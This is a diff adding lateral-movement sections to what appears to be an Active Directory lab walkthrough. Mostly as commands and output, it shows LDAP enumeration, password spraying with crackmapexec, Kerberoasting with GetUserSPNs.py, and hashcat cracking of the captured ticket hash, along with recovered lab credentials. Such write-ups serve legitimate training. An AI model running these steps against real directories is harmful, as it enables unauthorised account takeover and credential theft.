@@ -98,3 +98,120 @@ $krb5asrep$23$doreen.elana@CHANGE.ME:9fb4b16c4249adbe79033321da923d1f$7d716780c0
 ```
 doreen.elana:1992
 ```
+# Lateral Movement
+## Password Spraying
+```bash 
+ldapsearch -h 10.10.10.100 -x -b "DC=change,DC=me" | grep -i "company default password"
+```
+```bash
+description: Company default password(Reset ASAP)
+...
+sAMAccountName: nichole.janelle
+...
+...
+description: Company default password(Reset ASAP)
+...
+sAMAccountName: gavrielle.guinna
+```
+> Create a password list.
+```
+echo "change" >> potential.txt
+hashcat -a 6 potential.txt ?d?d?d --force --stdout > password.txt
+```
+> Using crackmapexec, you can bruteforce either accounts using a password list.
+
+```bash
+cme smb 10.10.10.100 -u nichole.janelle -p password.txt
+cme smb 10.10.10.100 -u Gavrielle.Guinna -p password.txt
+```
+
+```bash
+SMB         10.10.10.100    445    DC               [+] change.me\nichole.janelle:change132 
+SMB         10.10.10.100    445    DC               [+] change.me\Gavrielle.Guinna:change132  
+```
+
+
+## Kerberoast
+```bash
+ldapsearch -h 10.10.10.100 -x -b "DC=change,DC=me" | grep -i service
+```
+
+```bash
+servicePrincipalName: mssql_svc/mssqlserver.change.me
+servicePrincipalName: http_svc/httpserver.change.me
+servicePrincipalName: exchange_svc/exserver.change.me
+```
+### Resetting user account 
+> To use the account you will need to reset the password.
+> description: New user-generated password: =W{Z5FM
+```
+smbpasswd -r 10.10.10.100 -U 'jessika.luella'
+```
+
+### Kerberoasting
+```
+GetUserSPNs.py -request -dc-ip 10.10.10.100 change.me/jessika.luella
+```
+
+```bash
+ServicePrincipalName             Name          MemberOf  PasswordLastSet             LastLogon  Delegation
+-------------------------------  ------------  --------  --------------------------  ---------  ----------
+mssql_svc/mssqlserver.change.me  mssql_svc               2021-06-16 23:28:33.186290  <never>
+http_svc/httpserver.change.me    http_svc                2021-06-07 22:42:54.144313  <never>
+exchange_svc/exserver.change.me  exchange_svc            2021-06-07 22:42:54.175986  <never>
+
+$krb5tgs$23$*http_svc$CHANGE.ME$change.me/http_svc*$19f16990dec720eb65e2b788371bd87d$e9ede30981e8c512832deb5ad60719d5d0f72a2fa8c0d091d42f896cb9aa3dfde8e8c03ec0a637f
+e0b16e969c157fc51b90b6f482b3a1006fe1649c06df17525c0fc79ebe53691914982c7fc431e8e1bbd4848ff21f37c6901c4732f51ae37848f2a36802518a60902f785a5e7d04c830cc3f27b031c37ebebc
+5d29fe133ec57750e7ab108f0333ed101fa063b62f55ad9fc4ae757afad9ab54b66976840943d9f38f4a74b8d1c52ab3d5625c069ee9f72cbb046a7e2637fcf16989a990713871afe8c1d8877cda1dbd901c
+27425630e1fbec72a3748652c003c4d28f706753194138bf45f64524fbd4ec2a5edbe6a75d6a929ddc563a11d87bf05d57e29543f01716a9064d813a92170d9aa167c8c69e49e915f49d67fe98673baa7426
+16ce40dc7ffc4d8e9c609cfd2323958481942922d69a41b635a4c8b3994b1a3d4b985a298097bf55d64c351f10b3a0fed6e98235baf669c3a30ee18acac7cffd93587843e39bef05a2a3dd41fabe38b2efe9
+a36791e809adf80cb5d10d014f34a54eeeade620d335a18e2ee0b6eb939ad47d272f0169b783980a817aff900fc4238fbb696578b6400a7ccaf2e4f64a55d10f6d2adb13ed9e32711ef4f3902e28afd0d338
+1f825da24ed51580c6910cc40968596765bca0cc1adfd667292c57679a0b4bb65fa27fec70c2adfea5f29e4f0f0af9d7371086522220ad0ec1f17d4949bdd4907653c4f246350598bbf9f92249a18075b117
+0558109707438364332196e774cedf0cef1137e7cd61dbb83296c4bda39c2e166b1450454b5d89ddb7f64674e6695be6e211b9ac9670be02a4b5e6cbf0f7e8f3ce3f89ebdaeb83e5fc4b16942ed8b5c53c02
+74905610109edc12b5a5ff923c65b2e7371a1c378978ae4a81cc71b0490fe043c9d7edca4f0c7d530ac3214581c64c7dc6efafbd104c515564bf2e16a30dfe8d0055944f1dcd829ebe9c72cbfe8b5df79b3b
+1deabe3743396d0a8ee291bb2379a5345e4859c50ed8bef07c528822588daebbf92aba7c3996d08b36b90b02b5b52946a56a4885eb9a3d8cc486a8df921037f0cd07bbf05e252a22030fd6a2a3b05d6a61da
+877cc793f014ae3a12f60c05c531e3ae10a591bb68920a06627a0c4d0a6e9eeb6f83f31d96da757ab39985edc8f72584345a4bb45247d875b99220f37831406f9a8be817e59788d1f65d09ae4b68a7351db1
+bafbcd905daa1be703690f39a9846b37050832a32189d31708a4b20ab9962664c748e8a846195a7f6c03d37fd5ff19e9b08e1a87f3aa0df621c9045735b278581b5b202032c5633f27c68f374776a9f1a919
+93c2b37                                                                          
+```
+## Hashcat 
+```bash
+hashcat.exe -m 13100 -a 0 hashes.txt password.txt
+```
+```bash
+$krb5tgs$23$*http_svc$CHANGE.ME$change.me/http_svc*$afb105
+fedd7b6bf5e44cdb9c926c23b6$80dac356f33a4f59bcaab494541e86a
+7a4305bd55d6474c7f1e21d7dd0ab3841929d3ad5e081cd62cf964462c
+1b95bae2876df643709afa701a69a2bc4be52158e52e45fcaa4641a06e
+a74f5eb0a21d56c84542098629809529d378d8a98bf5686911e4942d0f
+0a8d282ce9afa0bae2f1b70f580cfeaf2baca3b8fbbe8caa781f29031d
+af74aebef5122ee7b7810465f6d8c764ff217fd7572e0d3d12a9d465818
+df291d7aeabebcb501de79a46107b0ac345705e8a4ee271b5e5091e04ce
+79287753939171d0258018afae691eb87b904d017249b7dcb37c2ccce76
+9778ab54884df9c31447da2f48dd8e4c2eab1a261d214744a319d7d5100
+798238d201af0016008f77cec049c1dfad1641df2e72e60dd3b495a34ab
+194fdfcd4dc249a4e9b92bc4108230695eced5ee95506fdb550b1a4285f
+a3cf0413073fbc626c1a53bfaac63c978ad6ee678a030bf596a3014337b
+ee773e5e87c4937662dbd3e96b2bf468ab0b8965c8481f02b6f20b4f9f2
+21dab91f3f466076d840179fdc882fb5fdb57535cc817a23d55f5e5ec94
+39e625d6904754691e39b8eff13c12a0a6310c3a68878eb49ec6d88080c
+b5029c827f29534c14f01f6d2080bb9996602960391babbbc3eec28cd81
+293734284c0689115526b5454cbe949b1f69dceff586292e60ef2c4a838
+ccd12cd1a68148be9c2560cc71c0074c9fdc94570e6ba4881fc2626ebc13
+751efaa8338d6c49042a4ff1b725c0646c400511310f990aab3e826fb40
+762aba74efa6989badf7bbfc168f969cad4259380b1d99e1bfca6135462a
+d321062c25974235cf2ed09368d41f02688bcba16d2170203f9eb5bbe929
+e1da21d49ca3b911fea1d258c3a177bb0887904c23a9ae88643cbbb6087e
+b53a9175cb9c4b8334b64bc77917e290438e4916c480538c61744935c1dc
+64a14eb3fa66e2c2e861f7ddd4ce566ff7604c550bf7597cce9bce039d83
+1cef22b4a26fdf0687f9bc9d636df3719338170a63742a07eeab36d45f23
+c29a4e3149124bf2e48f4543ff1f99071592a5556a932fc531d4ba2a390e
+b1edfd5d9a18b88fb2c02a2056a3e576a95449548f01b6766e03a937b783
+a45bdf6e2f09f3d87004122787f6100122775879b8851bc594bd71958c2a
+1b215efb8a781de8a7d190f001670139c158080f3706bf316c51b68327f6
+e7614a3224a49b35ba6c1ffae2f18d32a9f3651ed45453df1677ec9dd95b
+e0ab5f1ab113976aeb9445f8fb2fdbf255ae59fd8ef4333a269b4771acd3
+349ea22433fc8a2e330be4e974e3e4a926c5151bdef7f208824f8996154f
+67a9799783e8a742fdb:mike
+```
+> http_svc: mike
